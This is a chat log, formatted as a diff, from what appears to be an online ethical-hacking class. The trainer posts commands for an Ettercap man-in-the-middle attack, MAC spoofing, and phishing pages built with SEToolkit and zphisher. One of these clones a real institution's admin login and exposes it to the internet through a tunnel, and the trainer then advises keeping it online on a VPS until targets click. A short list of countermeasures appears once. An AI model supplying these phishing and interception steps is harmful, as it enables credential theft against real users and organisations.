@@ -1,0 +1,62 @@
+00:20:35	Pranati Sethy:	1
+00:20:43	sai karthik sastry guggilla:	1
+00:23:39	HS Trainer:	Practical :man in the middle attack with Ettercapterminal 1:sudo suecho 1 > /proc/sys/net/ipv4/ip_forward
+00:37:17	sai karthik sastry guggilla:	sir your voice is breaking
+00:37:49	sai karthik sastry guggilla:	sir i can not find any host
+00:39:35	HS Trainer:	if more than 1 person perform same attack at same time the attack will become dos attack
+00:40:47	Pranati Sethy:	yes
+00:40:49	subhani shaik:	yes sir
+00:49:50	HS Trainer:	sudo ifconfig eth0 down
+00:51:06	HS Trainer:	sudo macchanger -r eth0
+00:52:19	HS Trainer:	sudo ifconfig eth0 up
+00:55:41	HS Trainer:	sudo ifconfig eth0 down
+00:59:00	HS Trainer:	sudo macchanger -m 00:11:22:4b:2a:1c eth0
+00:59:28	HS Trainer:	sudo ifconfig eth0 up
+01:02:39	HS Trainer:	To rollover to original mac addresssudo ifconfig eth0 downsudo macchanger -p eth0sudo ifconfig eth0 up
+01:04:02	Raghuveer Reddy:	1
+01:04:05	Pranati Sethy:	1
+01:04:06	Shravan Kumar:	1
+01:04:07	sai karthik sastry guggilla:	1
+01:04:39	HS Trainer:	let wait for 1 minute
+01:05:52	subhani shaik:	While assigning a new Mac address, Can we use the alphabets a to z and numeric 0 to 9?
+01:06:38	subhani shaik:	Okay sir
+01:06:39	Shravan Kumar:	after changing mac address, will it long lasted or any particular time period
+01:07:07	Shravan Kumar:	ok
+01:12:12	HS Trainer:	Countermeasures:1. disable dhcp option in router2. Enable Mac address Filtering to avoid mac spoofing3. Enable Anti arp-spoofing option in router4. Configure Static IP Address binding table
+01:21:07	subhani shaik:	Yes
+01:21:13	sai karthik sastry guggilla:	yes
+01:21:41	sai karthik sastry guggilla:	yes
+01:21:42	Pranati Sethy:	yes
+01:21:55	sai karthik sastry guggilla:	no
+01:29:22	sai karthik sastry guggilla:	yes
+01:33:28	subhani shaik:	Yes
+01:43:25	Srividya Poshala:	best social eng movie catch me if u can movie
+01:49:16	sai karthik sastry guggilla:	yes
+01:49:20	subhani shaik:	Okay sir
+01:49:27	HS Trainer:	break for 10 minutes
+02:08:05	HS Trainer:	Practical 1:Steps to create phishing page in Lan level using SEToolkitoptions in SETOOLKIT:sudo setoolkit1232IP address for the POST back in Harvester/Tabnabbing [192.168.0.178]: (hit enter)then enter the website which you want to clone
+02:10:59	sai karthik sastry guggilla:	sir which website is best to see the cyber news
+02:12:04	HS Trainer:	Replying to "sir which website is..."
+
+thehackernews.com
+02:12:28	sai karthik sastry guggilla:	Replying to "sir which website is..."
+
+k sir
+02:20:17	Prem Aditya Dhulipala:	1
+02:20:21	Shravan Kumar:	1
+02:35:47	HS Trainer:	Creating phishing page in wan level using setoolkitterminal 1:cd Downloads./localtonet authtoken [license key]terminal 2:sudo setoolkit1232IP address for the POST back in Harvester/Tabnabbing [192.168.0.178]:[localtonet subdomain]Enter the url to clone: http://ruce.ac.in/official/admin-login.php
+02:42:07	HS Trainer:	In all port tunneling softwares free softwares modifying subdomains they don't provide.
+02:42:40	sai karthik sastry guggilla:	1
+02:42:41	Pranati Sethy:	1
+02:42:41	Shravan Kumar:	yes please
+02:52:21	HS Trainer:	creating readymade phishing pages using zphishervisit https://github.com/htr-tech/zphisher from firefox browserterminal:git clone https://github.com/htr-tech/zphisher.gitcd zphishersudo bash zphisher.shSelect an option : 2Select an option : 1Select a port forwarding service : 2
+02:53:18	Shravan Kumar:	we have to keep our device alive until the target user clicked the link, right.
+02:53:40	HS Trainer:	Replying to "we have to keep our ..."
+
+yes
+02:53:58	HS Trainer:	Replying to "we have to keep our ..."
+
+or host it on virtual private server
+02:54:20	Shravan Kumar:	Replying to "we have to keep our ..."
+
+okay
